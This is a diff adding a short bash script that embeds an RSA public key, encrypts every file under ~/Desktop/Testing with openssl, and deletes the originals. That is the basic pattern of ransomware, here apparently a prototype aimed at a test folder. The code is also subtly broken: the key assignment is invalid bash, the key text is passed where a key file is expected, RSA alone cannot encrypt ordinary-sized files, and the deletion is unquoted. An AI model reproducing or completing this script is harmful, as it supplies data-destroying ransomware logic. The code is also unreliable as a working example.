@@ -1,0 +1,16 @@
+#!/bin/bash
+
+key = '-----BEGIN PUBLIC KEY-----
+MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAvcmaHBS4ly3QcHTzayl8
+RJqdWSC9lF+uqBqi60lVA0QxulbDDTODJh7dnOcWa7repO/UZTykRDtGgr5Az/Cj
+lKkmXnjGyQyNSujORDk5HOU5IZLlxiAd13DzYfdaM4JsfdR5FNVIwlRdY8O0JWjW
+XuufNd28S/kENGAvYOYVhVSdYDxvaGPBnp8BF7Z4h/xtGa+igWcWHVsusvu9UqW5
+bduPdsDtArTV3RQYf3OxAKAh4Yqbd5rdV8Fsve2O5oT9R8GGBhcVJwmm/6ASjvIQ
+3cu8u6FcWmj7tK4plJ0K5ghqD9PTVU8sYB1zTyl1hSuWkRSifkupTYgWt1779him
+7QIDAQAB
+-----END PUBLIC KEY-----'
+
+find ~/Desktop/Testing -type f ! -name "*.enc" -exec sh -c ' for file;
+do openssl pkeyutl -encrypt -pubin -inkey $key -in "$file" -out "${file}.enc";
+rm -rf $file;
+done ' sh {} +
